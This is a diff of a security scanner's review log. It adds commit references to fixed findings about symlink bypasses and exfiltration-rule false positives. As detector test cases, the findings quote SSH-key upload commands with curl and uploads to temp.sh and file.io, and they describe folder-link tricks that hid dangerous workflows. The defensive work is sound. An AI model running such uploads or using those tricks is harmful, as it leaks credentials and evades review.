@@ -766,19 +766,19 @@ Kiro could not run code for this round: its new OS sandbox blocked Node on the r
 ### R-92 [high] Folder links that are not on the checked list, or point to the root, a path ending in `/`, or a folder of links, still pass as SAFE
 - Where: packages/frisk/src/core/vfs.ts (`isLinkChecked`, `addLinkedFiles`)
 - Scenario (tarball): `.github -> gh` with `gh/workflows/pr.yml` checking out PR code under `pull_request_target` gives SAFE 100 with no note (the real `.github/workflows/pr.yml` is DANGEROUS). `.windsurf -> w` with an injection in `w/rules/a.md`: SAFE, no note. `.claude -> .` (settings at the root), `.claude -> conf/` and `.claude -> conf` where `conf/settings.json` is itself a link: SAFE with only a note. (Expected: the findings of the real files.)
-- Status: fixed: every link is resolved, whatever its name. A link to a folder (the root included, trailing `/` removed) copies each file under it whose new path is a checked file (`.github -> gh` yields `.github/workflows/pr.yml`), and links inside that folder are followed too. Notes are kept for checked paths, now including the agent and CI folders themselves (`.github`, `.windsurf`, `.zed`, `.roo`…). Copies stop at the file limit with a note instead of failing the scan. Tests for each case, and an ordinary folder link (`lib -> src`) adds nothing.
+- Status: fixed (024093b): every link is resolved, whatever its name. A link to a folder (the root included, trailing `/` removed) copies each file under it whose new path is a checked file (`.github -> gh` yields `.github/workflows/pr.yml`), and links inside that folder are followed too. Notes are kept for checked paths, now including the agent and CI folders themselves (`.github`, `.windsurf`, `.zed`, `.roo`…). Copies stop at the file limit with a note instead of failing the scan. Tests for each case, and an ordinary folder link (`lib -> src`) adds nothing.
 
 ### R-93 [high] `mkdir -p ~/.aws && curl …` in a Dockerfile is a false critical `M1-EXFIL` (regression from the R-89 fix)
 - Where: packages/frisk/src/core/rules/install/exfil.ts (`CREDENTIAL_PATH`, widened in `3d0251f`)
 - Scenario: `RUN mkdir -p ~/.aws && curl -sSL https://awscli.amazonaws.com/… -o a.zip`, the usual AWS CLI install, gives `M1-EXFIL` critical, so DANGEROUS. `mkdir -p ~/.ssh && chmod 700 ~/.ssh` and `ssh-keyscan github.com >> ~/.ssh/known_hosts` followed by `curl` also match (the `known_hosts` case predates `3d0251f`).
-- Status: fixed: a credential path inside a shell command that only sets the folder up (`mkdir`, `chmod`, `chown`, `touch`, `ssh-keyscan`, `ssh-keygen`, also after `RUN` or `sudo`) is not a read. This is judged per command (`&&`, `||`, `;`), so `chmod 600 ~/.ssh/id_rsa; curl -F f=@$HOME/.ssh/id_rsa …` is still flagged. Tests for all four lines.
+- Status: fixed (024093b): a credential path inside a shell command that only sets the folder up (`mkdir`, `chmod`, `chown`, `touch`, `ssh-keyscan`, `ssh-keygen`, also after `RUN` or `sudo`) is not a read. This is judged per command (`&&`, `||`, `;`), so `chmod 600 ~/.ssh/id_rsa; curl -F f=@$HOME/.ssh/id_rsa …` is still flagged. Tests for all four lines.
 
 ### R-94 [medium] `CORE-UNPARSED` flags empty, comment-only and array configs
 - Where: packages/frisk/src/core/scan.ts (`unparsed`, used `!parseJsonc(f)`)
 - Scenario: an empty `.vscode/settings.json`, one that holds only a comment, or a `.vscode/mcp.json` holding `[]` gives a high `CORE-UNPARSED`, so CAUTION, though none of them hides anything.
-- Status: fixed: `CORE-UNPARSED` uses `jsoncFails()`, true only when the file holds something and `JSON.parse` fails after comments and trailing commas are removed. Tests for the three files; the R-87 missing-comma case is still a finding.
+- Status: fixed (024093b): `CORE-UNPARSED` uses `jsoncFails()`, true only when the file holds something and `JSON.parse` fails after comments and trailing commas are removed. Tests for the three files; the R-87 missing-comma case is still a finding.
 
 ### R-95 [low] `temp.sh` and `file.io` match ordinary script names and attributes
 - Where: packages/frisk/src/core/rules/install/exfil-endpoint.ts (`ENDPOINT`, added in `3d0251f`)
 - Scenario: `bash temp.sh`, `./scripts/temp.sh --fast` and `self.file.io` give `M1-EXFIL-ENDPOINT`.
-- Status: fixed: both hosts count only after `//`, as in a URL. Tests: the three lines are clean; `curl -T x https://temp.sh/up` and `curl -F file=@x https://file.io` are still flagged.
+- Status: fixed (024093b): both hosts count only after `//`, as in a URL. Tests: the three lines are clean; `curl -T x https://temp.sh/up` and `curl -F file=@x https://file.io` are still flagged.
